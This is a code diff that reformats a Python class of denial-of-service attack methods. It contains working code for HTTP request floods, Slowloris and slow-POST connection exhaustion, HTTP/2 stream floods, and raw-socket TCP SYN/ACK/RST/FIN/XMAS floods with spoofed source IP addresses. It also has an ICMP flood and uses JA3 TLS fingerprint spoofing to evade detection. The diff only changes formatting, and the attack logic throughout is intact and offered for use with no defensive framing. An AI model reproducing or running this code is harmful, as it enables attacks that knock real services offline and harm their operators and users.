@@ -48,28 +48,11 @@ class Methods:
     def HTTPExecutor(self, ExecutorID):
         LocalCount = 0
         LocalBytes = 0
-        HTTPMethodsList = {
-            "GET": "GET",
-            "POST": "POST",
-            "PUT": "PUT",
-            "HEAD": "HEAD",
-            "DELETE": "DELETE",
-            "PATCH": "PATCH",
-            "OPTIONS": "OPTIONS",
-            "CONNECT": "CONNECT",
-            "TRACE": "TRACE",
-        }
+        HTTPMethodsList = {"GET": "GET", "POST": "POST", "PUT": "PUT", "HEAD": "HEAD", "DELETE": "DELETE", "PATCH": "PATCH", "OPTIONS": "OPTIONS", "CONNECT": "CONNECT", "TRACE": "TRACE"}
         while self.Running.value:
             Sock = None
             try:
-                Sock = Fingerprint.CreateJa3Socket(
-                    self.IP,
-                    self.Port,
-                    self.Scheme,
-                    self.Host,
-                    self.Protocol,
-                    self.JAProfile,
-                )
+                Sock = Fingerprint.CreateJa3Socket(self.IP, self.Port, self.Scheme, self.Host, self.Protocol, self.JAProfile)
                 if not Sock:
                     continue
                 for _ in range(500):
@@ -77,9 +60,7 @@ class Methods:
                         break
                     try:
                         if self.Method == "RANDOM":
-                            CurrentMethod = random.choice(
-                                list(HTTPMethodsList.values())
-                            )
+                            CurrentMethod = random.choice(list(HTTPMethodsList.values()))
                         else:
                             CurrentMethod = HTTPMethodsList.get(self.Method, "GET")
                         UserAgent = random.choice(self.UserAgents)
@@ -128,27 +109,16 @@ class Methods:
         Connections = []
         for _ in range(200):
             try:
-                Sock = Fingerprint.CreateJa3Socket(
-                    self.IP,
-                    self.Port,
-                    self.Scheme,
-                    self.Host,
-                    self.Protocol,
-                    self.JAProfile,
-                )
+                Sock = Fingerprint.CreateJa3Socket(self.IP, self.Port, self.Scheme, self.Host, self.Protocol, self.JAProfile)
                 if Sock:
-                    Sock.sendall(
-                        f"GET {self.Path} HTTP/1.1\r\nHost: {self.Host}\r\n".encode()
-                    )
+                    Sock.sendall(f"GET {self.Path} HTTP/1.1\r\nHost: {self.Host}\r\n".encode())
                     Connections.append(Sock)
             except Exception:
                 pass
         while self.Running.value:
             for Sock in Connections[:]:
                 try:
-                    Sock.sendall(
-                        f"X-{RandomGenerator.RandomString(5)}: {RandomGenerator.RandomString(10)}\r\n".encode()
-                    )
+                    Sock.sendall(f"X-{RandomGenerator.RandomString(5)}: {RandomGenerator.RandomString(10)}\r\n".encode())
                     with self.StatsLock:
                         self.RequestsCount.value += 1
                 except Exception:
@@ -159,14 +129,7 @@ class Methods:
         Connections = []
         for _ in range(100):
             try:
-                Sock = Fingerprint.CreateJa3Socket(
-                    self.IP,
-                    self.Port,
-                    self.Scheme,
-                    self.Host,
-                    self.Protocol,
-                    self.JAProfile,
-                )
+                Sock = Fingerprint.CreateJa3Socket(self.IP, self.Port, self.Scheme, self.Host, self.Protocol, self.JAProfile)
                 if Sock:
                     RequestData = f"POST {self.Path} HTTP/1.1\r\nHost: {self.Host}\r\nContent-Length: 999999999\r\n\r\n"
                     Sock.sendall(RequestData.encode())
@@ -190,14 +153,7 @@ class Methods:
             Sock = None
             H2Connection = None
             try:
-                Sock = Fingerprint.CreateJa3Socket(
-                    self.IP,
-                    self.Port,
-                    self.Scheme,
-                    self.Host,
-                    self.Protocol,
-                    self.JAProfile,
-                )
+                Sock = Fingerprint.CreateJa3Socket(self.IP, self.Port, self.Scheme, self.Host, self.Protocol, self.JAProfile)
                 if not Sock:
                     continue
                 if self.Scheme == "https" and Sock.selected_alpn_protocol() != "h2":
@@ -213,17 +169,7 @@ class Methods:
                         break
                     try:
                         H2Connection.prioritize(StreamID, weight=random.randint(1, 256))
-                        Headers = [
-                            (":method", "POST" if "POST" in self.Method else "GET"),
-                            (":scheme", self.Scheme),
-                            (":authority", self.Host),
-                            (
-                                ":path",
-                                f"{self.Path}?s={StreamID}&={int(time.time() * 1000000)}",
-                            ),
-                            ("user-agent", random.choice(self.UserAgents)),
-                            ("referer", random.choice(self.Referers)),
-                        ]
+                        Headers = [(":method", "POST" if "POST" in self.Method else "GET"), (":scheme", self.Scheme), (":authority", self.Host), (":path", f"{self.Path}?s={StreamID}&={int(time.time() * 1000000)}"), ("user-agent", random.choice(self.UserAgents)), ("referer", random.choice(self.Referers))]
                         H2Connection.send_headers(StreamID, Headers)
                         if "POST" in self.Method:
                             Body = os.urandom(65536)
@@ -265,14 +211,7 @@ class Methods:
             Sock = None
             H2Connection = None
             try:
-                Sock = Fingerprint.CreateJa3Socket(
-                    self.IP,
-                    self.Port,
-                    self.Scheme,
-                    self.Host,
-                    self.Protocol,
-                    self.JAProfile,
-                )
+                Sock = Fingerprint.CreateJa3Socket(self.IP, self.Port, self.Scheme, self.Host, self.Protocol, self.JAProfile)
                 if not Sock:
                     continue
                 H2Config = h2.config.H2Configuration(client_side=True)
@@ -319,31 +258,8 @@ class Methods:
         while self.Running.value:
             try:
                 SourceIP = RandomGenerator.RandomIP()
-                IPHeader = struct.pack(
-                    "!BBHHHBBH4s4s",
-                    69,
-                    0,
-                    40,
-                    random.randint(1, 65535),
-                    0,
-                    64,
-                    socket.IPPROTO_TCP,
-                    0,
-                    socket.inet_aton(SourceIP),
-                    socket.inet_aton(self.IP),
-                )
-                TCPHeader = struct.pack(
-                    "!HHLLBBHHH",
-                    random.randint(1024, 65535),
-                    self.Port,
-                    0,
-                    0,
-                    80,
-                    2,
-                    8192,
-                    0,
-                    0,
-                )
+                IPHeader = struct.pack("!BBHHHBBH4s4s", 69, 0, 40, random.randint(1, 65535), 0, 64, socket.IPPROTO_TCP, 0, socket.inet_aton(SourceIP), socket.inet_aton(self.IP))
+                TCPHeader = struct.pack("!HHLLBBHHH", random.randint(1024, 65535), self.Port, 0, 0, 80, 2, 8192, 0, 0)
                 Sock.sendto(IPHeader + TCPHeader, (self.IP, 0))
                 with self.StatsLock:
                     self.RequestsCount.value += 1
@@ -358,31 +274,8 @@ class Methods:
         while self.Running.value:
             try:
                 SourceIP = RandomGenerator.RandomIP()
-                IPHeader = struct.pack(
-                    "!BBHHHBBH4s4s",
-                    69,
-                    0,
-                    40,
-                    random.randint(1, 65535),
-                    0,
-                    64,
-                    socket.IPPROTO_TCP,
-                    0,
-                    socket.inet_aton(SourceIP),
-                    socket.inet_aton(self.IP),
-                )
-                TCPHeader = struct.pack(
-                    "!HHLLBBHHH",
-                    random.randint(1024, 65535),
-                    self.Port,
-                    0,
-                    0,
-                    80,
-                    16,
-                    8192,
-                    0,
-                    0,
-                )
+                IPHeader = struct.pack("!BBHHHBBH4s4s", 69, 0, 40, random.randint(1, 65535), 0, 64, socket.IPPROTO_TCP, 0, socket.inet_aton(SourceIP), socket.inet_aton(self.IP))
+                TCPHeader = struct.pack("!HHLLBBHHH", random.randint(1024, 65535), self.Port, 0, 0, 80, 16, 8192, 0, 0)
                 Sock.sendto(IPHeader + TCPHeader, (self.IP, 0))
                 with self.StatsLock:
                     self.RequestsCount.value += 1
@@ -397,31 +290,8 @@ class Methods:
         while self.Running.value:
             try:
                 SourceIP = RandomGenerator.RandomIP()
-                IPHeader = struct.pack(
-                    "!BBHHHBBH4s4s",
-                    69,
-                    0,
-                    40,
-                    random.randint(1, 65535),
-                    0,
-                    64,
-                    socket.IPPROTO_TCP,
-                    0,
-                    socket.inet_aton(SourceIP),
-                    socket.inet_aton(self.IP),
-                )
-                TCPHeader = struct.pack(
-                    "!HHLLBBHHH",
-                    random.randint(1024, 65535),
-                    self.Port,
-                    0,
-                    0,
-                    80,
-                    4,
-                    8192,
-                    0,
-                    0,
-                )
+                IPHeader = struct.pack("!BBHHHBBH4s4s", 69, 0, 40, random.randint(1, 65535), 0, 64, socket.IPPROTO_TCP, 0, socket.inet_aton(SourceIP), socket.inet_aton(self.IP))
+                TCPHeader = struct.pack("!HHLLBBHHH", random.randint(1024, 65535), self.Port, 0, 0, 80, 4, 8192, 0, 0)
                 Sock.sendto(IPHeader + TCPHeader, (self.IP, 0))
                 with self.StatsLock:
                     self.RequestsCount.value += 1
@@ -436,31 +306,8 @@ class Methods:
         while self.Running.value:
             try:
                 SourceIP = RandomGenerator.RandomIP()
-                IPHeader = struct.pack(
-                    "!BBHHHBBH4s4s",
-                    69,
-                    0,
-                    40,
-                    random.randint(1, 65535),
-                    0,
-                    64,
-                    socket.IPPROTO_TCP,
-                    0,
-                    socket.inet_aton(SourceIP),
-                    socket.inet_aton(self.IP),
-                )
-                TCPHeader = struct.pack(
-                    "!HHLLBBHHH",
-                    random.randint(1024, 65535),
-                    self.Port,
-                    0,
-                    0,
-                    80,
-                    1,
-                    8192,
-                    0,
-                    0,
-                )
+                IPHeader = struct.pack("!BBHHHBBH4s4s", 69, 0, 40, random.randint(1, 65535), 0, 64, socket.IPPROTO_TCP, 0, socket.inet_aton(SourceIP), socket.inet_aton(self.IP))
+                TCPHeader = struct.pack("!HHLLBBHHH", random.randint(1024, 65535), self.Port, 0, 0, 80, 1, 8192, 0, 0)
                 Sock.sendto(IPHeader + TCPHeader, (self.IP, 0))
                 with self.StatsLock:
                     self.RequestsCount.value += 1
@@ -475,31 +322,8 @@ class Methods:
         while self.Running.value:
             try:
                 SourceIP = RandomGenerator.RandomIP()
-                IPHeader = struct.pack(
-                    "!BBHHHBBH4s4s",
-                    69,
-                    0,
-                    40,
-                    random.randint(1, 65535),
-                    0,
-                    64,
-                    socket.IPPROTO_TCP,
-                    0,
-                    socket.inet_aton(SourceIP),
-                    socket.inet_aton(self.IP),
-                )
-                TCPHeader = struct.pack(
-                    "!HHLLBBHHH",
-                    random.randint(1024, 65535),
-                    self.Port,
-                    0,
-                    0,
-                    80,
-                    41,
-                    8192,
-                    0,
-                    0,
-                )
+                IPHeader = struct.pack("!BBHHHBBH4s4s", 69, 0, 40, random.randint(1, 65535), 0, 64, socket.IPPROTO_TCP, 0, socket.inet_aton(SourceIP), socket.inet_aton(self.IP))
+                TCPHeader = struct.pack("!HHLLBBHHH", random.randint(1024, 65535), self.Port, 0, 0, 80, 41, 8192, 0, 0)
                 Sock.sendto(IPHeader + TCPHeader, (self.IP, 0))
                 with self.StatsLock:
                     self.RequestsCount.value += 1
@@ -571,9 +395,7 @@ class Methods:
                 Header = struct.pack("!BBHHH", 8, 0, 0, PacketID, 1)
                 Data = os.urandom(2048)
                 Checksum = RandomGenerator.CalculateChecksum(Header + Data)
-                Header = struct.pack(
-                    "!BBHHH", 8, 0, socket.htons(Checksum), PacketID, 1
-                )
+                Header = struct.pack("!BBHHH", 8, 0, socket.htons(Checksum), PacketID, 1)
                 Sock.sendto(Header + Data, (self.IP, 0))
                 with self.StatsLock:
                     self.RequestsCount.value += 1
